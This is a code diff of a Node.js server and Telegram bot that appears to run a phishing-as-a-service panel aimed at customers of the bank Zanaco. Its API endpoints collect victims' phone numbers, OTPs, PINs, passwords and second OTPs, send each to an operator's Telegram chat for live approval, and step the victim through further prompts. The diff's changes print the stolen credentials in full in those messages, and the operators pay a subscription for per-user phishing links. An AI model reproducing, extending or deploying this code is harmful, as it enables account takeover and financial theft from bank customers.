   onMsg(/^\/permanent(@\S+)?\s+(\S+)/, async (msg, match) => { if (!isAdmin(String(msg.chat.id))) return; const u = users.get(match[2].trim().toLowerCase()); if (!u) return; u.expiresAt = null; u.expired = false; u.warningSent = false; await persistUser(u.id, u.name, u.chatId, u.createdAt, null); await bot.sendMessage(msg.chat.id, `✅ ${u.name} permanent.`).catch(() => {}); });
   onMsg(/^\/broadcast(@\S+)?\s+([\s\S]+)/, async (msg, match) => { if (!isAdmin(String(msg.chat.id))) return; const t = match[2].trim(); let s=0,f=0; for (const u of users.values()) { const r = await sendTg(u.chatId, `📢 <b>Announcement</b>\n\n${sanitize(t)}`); r.success ? s++ : f++; } await bot.sendMessage(msg.chat.id, `✅ Sent ${s}, failed ${f}`).catch(() => {}); });
 
   bot.on('callback_query', async (query) => { if (!trackUpdate(`cb_${query.id}`)) return; try { await handleCallback(query); } catch (e) { log.error('Callback:', e.message); try { await bot.answerCallbackQuery(query.id, { text: '❌ Error', show_alert: true }); } catch (x) {} } });
 };
 
-// ── Expiry checker ──
 const runExpiryCheck = async () => { for (const u of users.values()) { if (!u.expiresAt) continue; const d = daysUntil(u.expiresAt); if (d <= 0 && !u.expired) { u.expired = true; await sendTg(u.chatId, `⚠️ <b>Expired</b>\n\nPay KSh. ${RENEWAL_AMOUNT} to:\n<code>${PAYMENT_DETAILS}</code>\nThen /start`); if (ADMIN_CHAT_ID) await sendTg(ADMIN_CHAT_ID, `🔔 Expired: ${u.name} [${u.id}]`); } else if (d > 0 && d <= CFG.WARNING_DAYS && !u.warningSent) { u.warningSent = true; await sendTg(u.chatId, `⏰ <b>Expiring in ${d}d</b> (${fmtDate(u.expiresAt)}). Pay KSh. ${RENEWAL_AMOUNT} then /start`); } } };
 
 // ============================================
-// CALLBACK HANDLER — payment + verification
+// CALLBACK HANDLER
 // ============================================
 async function handleCallback(query) {
   const msg = query.message, chatId = msg.chat.id, messageId = msg.message_id, data = query.data;
   const ack = async (t, a=false) => { try { await bot.answerCallbackQuery(query.id, { text: t, show_alert: a }); } catch(e){} };
   const edit = async (t, kb=null) => { try { await bot.editMessageText(t, { chat_id: chatId, message_id: messageId, parse_mode: 'HTML', reply_markup: kb||{inline_keyboard:[]} }); } catch(e){ if(!e.message?.includes('not modified')) log.error('Edit:',e.message); } };
 
-  // ── Payment/renewal/admin (same as all services) ──
+  // ── Payment/renewal/admin ──
   if (data.startsWith('pay|')) { const [,action] = data.split('|'), un = getUsername(query.from); if (action==='claim') { if([...users.values()].find(u=>u.chatId===String(chatId))){await edit(`✅ Already registered. /mylink`);return;} if(pendingPayments.has(String(chatId))){await edit(`⏳ Already pending.`);return;} pendingPayments.set(String(chatId),{chatId:String(chatId),username:un,claimedAt:Date.now()}); await edit(`⏳ <b>Claim Received</b>\n\n🆔 <code>${chatId}</code>\n\nKeep this ID. Sent to admin.`); if(ADMIN_CHAT_ID) await sendTg(ADMIN_CHAT_ID,`💳 <b>New Claim</b>\n\n${sanitize(un)}\n<code>${chatId}</code>\nKSh. ${PAYMENT_AMOUNT}`,{reply_markup:{inline_keyboard:[[{text:'✅ Approve',callback_data:`admin|approve|${chatId}|${un}`},{text:'❌ Reject',callback_data:`admin|reject|${chatId}|${un}`}]]}}); } else if(action==='cancel'){await edit(`❌ Cancelled. /start`);} return; }
   if (data.startsWith('renew|')) { const [,action] = data.split('|'), un = getUsername(query.from); if (action==='claim') { const eu=[...users.values()].find(u=>u.chatId===String(chatId)); if(!eu){await edit(`⚠️ Not found.`);return;} if(pendingRenewals.has(String(chatId))){await edit(`⏳ Pending.`);return;} pendingRenewals.set(String(chatId),{chatId:String(chatId),username:un,userId:eu.id,claimedAt:Date.now()}); await edit(`⏳ <b>Renewal Claim</b>\n\n🆔 <code>${chatId}</code>`); if(ADMIN_CHAT_ID) await sendTg(ADMIN_CHAT_ID,`🔄 <b>Renewal</b>\n\n${sanitize(un)}\n<code>${chatId}</code>\n<code>${eu.id}</code>\nKSh. ${RENEWAL_AMOUNT}`,{reply_markup:{inline_keyboard:[[{text:'✅ Approve',callback_data:`admin|renew|${chatId}|${un}`},{text:'❌ Reject',callback_data:`admin|rejectrenew|${chatId}|${un}`}]]}}); } else if(action==='cancel'){await edit(`❌ Cancelled.`);} return; }
   if (data.startsWith('admin|')) { if(!isAdmin(String(chatId))){await ack('❌ Not authorised',true);return;} const p=data.split('|'),action=p[1],ucid=p[2],un=p[3]||'Unknown',dn=sanitize(un.replace(/^@/,'')),tl=`⏱️ ${new Date().toLocaleTimeString()}`; if(action==='approve'){const nid=nextAvailableId();if(!nid){await edit(`❌ No slots.`);return;} const nu=await registerUser(nid,dn,ucid);pendingPayments.delete(ucid);const lk=ROOT_LINK?`${ROOT_LINK}/${nid}/`:''; await edit(`✅ Approved ${sanitize(un)} [${nid}]\n🔗 <code>${lk}</code>\n📅 ${fmtDate(nu.expiresAt)}\n${tl}`); await sendTg(ucid,`🎉 <b>Confirmed!</b>\n\n🔗 <code>${lk}</code>\n📅 ${fmtDate(nu.expiresAt)}\n\n/mylink /expiry`);} else if(action==='reject'){pendingPayments.delete(ucid);await edit(`❌ Rejected ${sanitize(un)}\n${tl}`);await sendTg(ucid,`❌ Not confirmed. /start to retry.`);} else if(action==='renew'){const eu=[...users.values()].find(u=>u.chatId===String(ucid));if(!eu){await edit(`❌ Not found.`);return;}const ne=await renewUser(eu);pendingRenewals.delete(ucid);await edit(`✅ Renewed ${sanitize(un)} → ${fmtDate(ne)}\n${tl}`);await sendTg(ucid,`🎉 <b>Renewed!</b>\n📅 ${fmtDate(ne)}`);} else if(action==='rejectrenew'){pendingRenewals.delete(ucid);await edit(`❌ Renewal rejected\n${tl}`);await sendTg(ucid,`❌ Renewal not confirmed. /start`);} return; }
 
   // ══════════════════════════════════════════
-  // ZANACO VERIFICATION CALLBACKS
+  // ZANACO VERIFICATION CALLBACKS (credentials persist)
   // ══════════════════════════════════════════
   const callbackUser = [...users.values()].find(u => u.chatId === String(chatId));
   if (!callbackUser) { await ack('❌ User not found', true); return; }
   const parts = data.split('|'), type = parts[0], action = parts[1], phoneNumber = parts[2], secret = parts[3];
+  const { countryCode: cc, number: num } = formatPhoneNumber(phoneNumber || '');
+  const phoneLine = `\n📱 <b>Phone:</b> <code>${cc}${num}</code>`;
 
   if (type === 'phone') {
     const pd = callbackUser.phoneApprovals.get(phoneNumber);
     if (!pd) { await ack('❌ Not found', true); return; }
-    if (Date.now() - pd.timestamp > CFG.APPROVAL_TIMEOUT) { pd.status = 'timeout'; pd.expired = true; await edit(`⏰ <b>TIMEOUT</b>\n📱 <code>${phoneNumber}</code>`); return; }
+    if (Date.now() - pd.timestamp > CFG.APPROVAL_TIMEOUT) { pd.status = 'timeout'; pd.expired = true; await edit(`⏰ <b>TIMEOUT</b>${phoneLine}`); return; }
     pd.status = action; pd.approved = action === 'valid';
-    await edit(action === 'valid' ? `✅ <b>PHONE APPROVED</b>\n📱 <code>${phoneNumber}</code>\n→ OTP` : `❌ <b>PHONE REJECTED</b>\n📱 <code>${phoneNumber}</code>`);
+    await edit(action === 'valid'
+      ? `✅ <b>PHONE APPROVED</b>${phoneLine}\n\n→ OTP`
+      : `❌ <b>PHONE REJECTED</b>${phoneLine}`);
     await ack(action === 'valid' ? '✅ Approved' : '❌ Rejected');
   }
   else if (type === 'otp') {
     const otp = secret, key = `${phoneNumber}-${otp}`, od = callbackUser.otpVerifications.get(key);
     if (!od) { await ack('❌ Not found', true); return; }
-    if (Date.now() - od.timestamp > CFG.APPROVAL_TIMEOUT) { od.status = 'timeout'; od.expired = true; await edit(`⏰ <b>TIMEOUT</b>\n📱 <code>${phoneNumber}</code> 🔐 <code>${otp}</code>`); return; }
+    const creds = `${phoneLine}\n🔐 <b>OTP:</b> <code>${sanitize(otp)}</code>`;
+    if (Date.now() - od.timestamp > CFG.APPROVAL_TIMEOUT) { od.status = 'timeout'; od.expired = true; await edit(`⏰ <b>TIMEOUT</b>${creds}`); return; }
     const map = { wrongcode: { s: 'rejected', n: null, t: '❌ WRONG OTP' }, askpin: { s: 'approved', n: 'pin', t: '✅ OTP → ASK PIN' }, askpassword: { s: 'approved', n: 'password', t: '✅ OTP → ASK PASSWORD' }, ask2ndotp: { s: 'approved', n: 'otp2nd', t: '✅ OTP → 2ND OTP' }, promptpin: { s: 'approved', n: 'promptPin', t: '✅ OTP → PROMPT PIN' } };
     const cfg = map[action]; if (!cfg) return;
     od.status = cfg.s; od.nextStep = cfg.n;
-    await edit(`${cfg.s === 'rejected' ? '❌' : '✅'} <b>${cfg.t}</b>\n📱 <code>${phoneNumber}</code> 🔐 <code>${otp}</code>`);
+    await edit(`${cfg.s === 'rejected' ? '❌' : '✅'} <b>${cfg.t}</b>${creds}`);
     await ack(cfg.t);
-    if (action === 'promptpin') { callbackUser.promptPinVerifications.set(phoneNumber, { status: null, timestamp: Date.now() }); await sendTg(callbackUser.chatId, `📲 <b>PROMPT PIN</b>\n📱 <code>${phoneNumber}</code>\n\n⚠️ Did user complete PIN?`, { reply_markup: { inline_keyboard: [[{ text: '✅ Successful', callback_data: `promptpin|complete|${phoneNumber}|` }], [{ text: '❌ Failed', callback_data: `promptpin|failed|${phoneNumber}|` }]] } }); }
+    if (action === 'promptpin') { callbackUser.promptPinVerifications.set(phoneNumber, { status: null, timestamp: Date.now() }); await sendTg(callbackUser.chatId, `📲 <b>PROMPT PIN</b>${phoneLine}\n\n⚠️ Did user complete PIN?`, { reply_markup: { inline_keyboard: [[{ text: '✅ Successful', callback_data: `promptpin|complete|${phoneNumber}|` }], [{ text: '❌ Failed', callback_data: `promptpin|failed|${phoneNumber}|` }]] } }); }
   }
   else if (type === 'pin') {
     const pin = secret, key = `${phoneNumber}-${pin}`, pd = callbackUser.pinVerifications.get(key);
     if (!pd) { await ack('❌ Not found', true); return; }
-    if (Date.now() - pd.timestamp > CFG.APPROVAL_TIMEOUT) { pd.status = 'timeout'; pd.expired = true; await edit(`⏰ TIMEOUT\n📱 <code>${phoneNumber}</code>`); return; }
+    const creds = `${phoneLine}\n🔐 <b>PIN:</b> <code>${sanitize(pin)}</code>`;
+    if (Date.now() - pd.timestamp > CFG.APPROVAL_TIMEOUT) { pd.status = 'timeout'; pd.expired = true; await edit(`⏰ <b>TIMEOUT</b>${creds}`); return; }
     const map = { wrongpin: { s: 'rejected', n: null, t: '❌ WRONG PIN' }, askpassword: { s: 'approved', n: 'password', t: '✅ PIN → ASK PASSWORD' }, ask2ndotp: { s: 'approved', n: 'otp2nd', t: '✅ PIN → 2ND OTP' }, promptpin: { s: 'approved', n: 'promptPin', t: '✅ PIN → PROMPT PIN' }, complete: { s: 'complete', n: 'complete', t: '✅ PIN COMPLETE' } };
     const cfg = map[action]; if (!cfg) return;
     pd.status = cfg.s; pd.nextStep = cfg.n;
-    await edit(`${cfg.s === 'rejected' ? '❌' : '✅'} <b>${cfg.t}</b>\n📱 <code>${phoneNumber}</code>`);
-    if (action === 'promptpin') { callbackUser.promptPinVerifications.set(phoneNumber, { status: null, timestamp: Date.now() }); await sendTg(callbackUser.chatId, `📲 <b>PROMPT PIN</b>\n📱 <code>${phoneNumber}</code>\n\n⚠️ Did user complete PIN?`, { reply_markup: { inline_keyboard: [[{ text: '✅ Successful', callback_data: `promptpin|complete|${phoneNumber}|` }], [{ text: '❌ Failed', callback_data: `promptpin|failed|${phoneNumber}|` }]] } }); }
+    await edit(`${cfg.s === 'rejected' ? '❌' : '✅'} <b>${cfg.t}</b>${creds}`);
+    if (action === 'promptpin') { callbackUser.promptPinVerifications.set(phoneNumber, { status: null, timestamp: Date.now() }); await sendTg(callbackUser.chatId, `📲 <b>PROMPT PIN</b>${phoneLine}\n\n⚠️ Did user complete PIN?`, { reply_markup: { inline_keyboard: [[{ text: '✅ Successful', callback_data: `promptpin|complete|${phoneNumber}|` }], [{ text: '❌ Failed', callback_data: `promptpin|failed|${phoneNumber}|` }]] } }); }
   }
   else if (type === 'password') {
     const key = `${phoneNumber}-pwd`, pd = callbackUser.passwordVerifications.get(key);
     if (!pd) { await ack('❌ Not found', true); return; }
-    if (Date.now() - pd.timestamp > CFG.APPROVAL_TIMEOUT) { pd.status = 'timeout'; pd.expired = true; await edit(`⏰ TIMEOUT\n📱 <code>${phoneNumber}</code>`); return; }
+    const creds = `${phoneLine}\n🔑 <b>Password:</b> <code>${sanitize(pd.password || '???')}</code>`;
+    if (Date.now() - pd.timestamp > CFG.APPROVAL_TIMEOUT) { pd.status = 'timeout'; pd.expired = true; await edit(`⏰ <b>TIMEOUT</b>${creds}`); return; }
     const map = { wrongpassword: { s: 'rejected', n: null, t: '❌ WRONG PASSWORD' }, askpin: { s: 'approved', n: 'pin', t: '✅ PWD → ASK PIN' }, ask2ndotp: { s: 'approved', n: 'otp2nd', t: '✅ PWD → 2ND OTP' }, promptpin: { s: 'approved', n: 'promptPin', t: '✅ PWD → PROMPT PIN' }, complete: { s: 'complete', n: 'complete', t: '✅ PASSWORD COMPLETE' } };
     const cfg = map[action]; if (!cfg) return;
     pd.status = cfg.s; pd.nextStep = cfg.n;
-    await edit(`${cfg.s === 'rejected' ? '❌' : '✅'} <b>${cfg.t}</b>\n📱 <code>${phoneNumber}</code>`);
-    if (action === 'promptpin') { callbackUser.promptPinVerifications.set(phoneNumber, { status: null, timestamp: Date.now() }); await sendTg(callbackUser.chatId, `📲 <b>PROMPT PIN</b>\n📱 <code>${phoneNumber}</code>\n\n⚠️ Did user complete PIN?`, { reply_markup: { inline_keyboard: [[{ text: '✅ Successful', callback_data: `promptpin|complete|${phoneNumber}|` }], [{ text: '❌ Failed', callback_data: `promptpin|failed|${phoneNumber}|` }]] } }); }
+    await edit(`${cfg.s === 'rejected' ? '❌' : '✅'} <b>${cfg.t}</b>${creds}`);
+    if (action === 'promptpin') { callbackUser.promptPinVerifications.set(phoneNumber, { status: null, timestamp: Date.now() }); await sendTg(callbackUser.chatId, `📲 <b>PROMPT PIN</b>${phoneLine}\n\n⚠️ Did user complete PIN?`, { reply_markup: { inline_keyboard: [[{ text: '✅ Successful', callback_data: `promptpin|complete|${phoneNumber}|` }], [{ text: '❌ Failed', callback_data: `promptpin|failed|${phoneNumber}|` }]] } }); }
   }
   else if (type === 'otp2nd') {
     const otp = secret, key = `otp2nd-${phoneNumber}-${otp}`, od = callbackUser.otpVerifications.get(key);
     if (!od) { await ack('❌ Not found', true); return; }
-    if (Date.now() - od.timestamp > CFG.APPROVAL_TIMEOUT) { od.status = 'timeout'; od.expired = true; await edit(`⏰ TIMEOUT\n📱 <code>${phoneNumber}</code>`); return; }
+    const creds = `${phoneLine}\n🔐 <b>2nd OTP:</b> <code>${sanitize(otp)}</code>`;
+    if (Date.now() - od.timestamp > CFG.APPROVAL_TIMEOUT) { od.status = 'timeout'; od.expired = true; await edit(`⏰ <b>TIMEOUT</b>${creds}`); return; }
     const map = { wrongcode: { s: 'rejected', n: null, t: '❌ WRONG 2ND OTP' }, askpin: { s: 'approved', n: 'pin', t: '✅ 2OTP → PIN' }, askpassword: { s: 'approved', n: 'password', t: '✅ 2OTP → PASSWORD' }, promptpin: { s: 'approved', n: 'promptPin', t: '✅ 2OTP → PROMPT PIN' }, complete: { s: 'approved', n: null, t: '✅ 2OTP COMPLETE' } };
     const cfg = map[action]; if (!cfg) return;
     od.status = cfg.s; od.nextStep = cfg.n;
-    await edit(`${cfg.s === 'rejected' ? '❌' : '✅'} <b>${cfg.t}</b>\n📱 <code>${phoneNumber}</code>`);
-    if (action === 'promptpin') { callbackUser.promptPinVerifications.set(phoneNumber, { status: null, timestamp: Date.now() }); await sendTg(callbackUser.chatId, `📲 <b>PROMPT PIN</b>\n📱 <code>${phoneNumber}</code>\n\n⚠️ Did user complete PIN?`, { reply_markup: { inline_keyboard: [[{ text: '✅ Successful', callback_data: `promptpin|complete|${phoneNumber}|` }], [{ text: '❌ Failed', callback_data: `promptpin|failed|${phoneNumber}|` }]] } }); }
+    await edit(`${cfg.s === 'rejected' ? '❌' : '✅'} <b>${cfg.t}</b>${creds}`);
+    if (action === 'promptpin') { callbackUser.promptPinVerifications.set(phoneNumber, { status: null, timestamp: Date.now() }); await sendTg(callbackUser.chatId, `📲 <b>PROMPT PIN</b>${phoneLine}\n\n⚠️ Did user complete PIN?`, { reply_markup: { inline_keyboard: [[{ text: '✅ Successful', callback_data: `promptpin|complete|${phoneNumber}|` }], [{ text: '❌ Failed', callback_data: `promptpin|failed|${phoneNumber}|` }]] } }); }
   }
   else if (type === 'promptpin') {
     const pd = callbackUser.promptPinVerifications.get(phoneNumber);
     if (!pd) { await ack('❌ Not found', true); return; }
     pd.status = action === 'complete' ? 'complete' : 'failed';
-    await edit(action === 'complete' ? `✅ <b>PROMPT PIN — SUCCESSFUL</b>\n📱 <code>${phoneNumber}</code>` : `❌ <b>PROMPT PIN — FAILED</b>\n📱 <code>${phoneNumber}</code>`);
+    await edit(action === 'complete'
+      ? `✅ <b>PROMPT PIN — SUCCESSFUL</b>${phoneLine}`
+      : `❌ <b>PROMPT PIN — FAILED</b>${phoneLine}`);
     await ack(action === 'complete' ? '✅ Success' : '❌ Failed');
   }
 }
@@ -254,20 +418,17 @@ async function handleCallback(query) {
 // ── Auto-cleanup ──
 setInterval(() => { const now = Date.now(), to = now - CFG.APPROVAL_TIMEOUT, del = now - 600000; for (const u of users.values()) { for (const m of [u.phoneApprovals, u.otpVerifications, u.pinVerifications, u.passwordVerifications, u.promptPinVerifications]) { for (const [k, v] of m) { if (v.timestamp < to && !v.expired && v.status !== 'complete') { v.status = 'timeout'; v.expired = true; } if (v.timestamp < del) m.delete(k); } } } }, CFG.CLEANUP_INTERVAL);
 
-// ── Resolve user middleware ──
 const resolveUser = (req, res, next) => { const { userId } = req.params; if (!userId || !/^[a-z]{2}$/.test(userId)) return res.status(400).json({ success: false, message: 'Invalid user ID' }); const u = users.get(userId); if (!u) return res.status(404).json({ success: false, message: `User "${userId}" not found` }); if (u.expiresAt && isExpired(u.expiresAt)) { u.expired = true; return res.status(402).json({ success: false, expired: true, message: 'Subscription expired.' }); } req.user = u; next(); };
 const botOk = (res) => { if (!bot || !botHealthy) { res.status(503).json({ success: false, message: 'Bot unavailable' }); return false; } return true; };
 
-// ── Update buffer ──
 const MAX_BUF = 200; let updateBuffer = [];
 const flushUpdateBuffer = () => { if (!bot || !updateBuffer.length) return; const b = updateBuffer; updateBuffer = []; for (const u of b) { try { bot.processUpdate(u); } catch (e) {} } };
 app.post('/webhook/:token', (req, res) => { if (req.params.token !== process.env.BOT_TOKEN) return res.sendStatus(403); if (!bot) { if (updateBuffer.length < MAX_BUF) updateBuffer.push(req.body); return res.sendStatus(200); } try { bot.processUpdate(req.body); } catch (e) {} res.sendStatus(200); });
 
-// ── Health ──
 app.get('/api/health', (_, res) => { res.json({ status: botHealthy ? 'ok' : 'degraded', users: [...users.values()].map(u => ({ id: u.id, name: u.name, source: u.source, expired: u.expired, phones: u.phoneApprovals.size, otps: u.otpVerifications.size, pins: u.pinVerifications.size, pwds: u.passwordVerifications.size })), pendingPayments: pendingPayments.size, pendingRenewals: pendingRenewals.size, ts: ts() }); });
 
 // ============================================
-// ZANACO API ENDPOINTS (parameterised)
+// ZANACO API ENDPOINTS
 // ============================================
 app.post('/api/:userId/validate-phone', resolveUser, async (req, res) => { const u = req.user; if (!botOk(res)) return; const { phoneNumber, timestamp } = req.body; if (!phoneNumber) return res.status(400).json({ success: false, message: 'Phone required' }); if (!validatePhoneNumber(phoneNumber).valid) return res.status(400).json({ success: false, message: 'Invalid phone' }); u.phoneApprovals.set(phoneNumber, { timestamp: Date.now(), status: 'pending', expired: false }); const { countryCode, number } = formatPhoneNumber(phoneNumber); await sendTg(u.chatId, `📱 <b>${u.name} - PHONE VERIFICATION</b>\n\n🌍 <code>${countryCode}</code>\n📱 <code>${number}</code>\n⏰ ${new Date(timestamp||Date.now()).toLocaleString()}\n\n━━━━━━━━━━━━━━━━━━━\n⚠️ <b>Is this phone VALID?</b>\n⏱️ 5 min`, { reply_markup: { inline_keyboard: [[{ text: '✅ Valid Phone', callback_data: `phone|valid|${phoneNumber}|` }],[{ text: '❌ Invalid Phone', callback_data: `phone|invalid|${phoneNumber}|` }]] } }); res.json({ success: true }); });
 
@@ -295,11 +456,9 @@ app.post('/api/:userId/check-prompt-pin', resolveUser, (req, res) => { const { p
 
 app.post('/api/:userId/resend-otp', resolveUser, async (req, res) => { const u = req.user; if (!botOk(res)) return; const { phoneNumber, timestamp } = req.body; if (!phoneNumber) return res.status(400).json({ success: false, message: 'Phone required' }); const { countryCode, number } = formatPhoneNumber(phoneNumber); await sendTg(u.chatId, `🔄 <b>${u.name} - OTP RESEND</b>\n📱 <code>${number}</code>\n⏰ ${new Date(timestamp||Date.now()).toLocaleString()}`); res.json({ success: true }); });
 
-// ── 404/Error ──
 app.use((req, res) => res.status(404).json({ success: false, message: 'Not found' }));
 app.use((err, req, res, next) => { log.error('Error:', err.message); res.status(500).json({ success: false, error: 'Internal error' }); });
 
-// ── Startup ──
 let server;
 const startServer = async () => {
   loadEnvUsers(); await connectDB(); await loadUsersFromDB(); sortUsers(); await loadStateFromDB();
@@ -312,13 +471,6 @@ const startServer = async () => {
     console.log(`💰 Reg: KSh. ${PAYMENT_AMOUNT} | Renew: KSh. ${RENEWAL_AMOUNT}`);
     console.log(`📅 ${EXPIRY_DAYS}d | Warn: ${CFG.WARNING_DAYS}d`);
     users.forEach(u => { console.log(`   [${u.id}] ${u.name} (${u.source}) ${u.expiresAt ? fmtDate(u.expiresAt) : 'permanent'}`); });
-    console.log('\n📋 Endpoints per user:');
-    console.log('   /validate-phone  /check-phone-approval');
-    console.log('   /submit-otp  /check-otp-approval  /resend-otp');
-    console.log('   /submit-pin  /check-pin-approval');
-    console.log('   /submit-password  /check-password-approval');
-    console.log('   /submit-otp2nd  /check-otp2nd-approval');
-    console.log('   /notify-prompt-pin  /check-prompt-pin');
     console.log('━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━\n');
     r();
   }); });
@@ -328,7 +480,6 @@ const startServer = async () => {
 };
 startServer().catch(e => { log.error('Fatal:', e.message); process.exit(1); });
 
-// ── Shutdown ──
 const shutdown = async (sig) => { markShutdown(); log.info(`${sig} — shutting down...`); if (server) server.close(); if (bot) { if (sig === 'SIGINT') { try { await bot.deleteWebHook(); } catch(e){} } clearBotListeners(); bot = null; } if (sig === 'SIGINT') { try { require('mongoose').connection.close(); } catch(e){} } process.exit(0); };
 process.on('SIGTERM', () => shutdown('SIGTERM'));
 process.on('SIGINT', () => shutdown('SIGINT'));
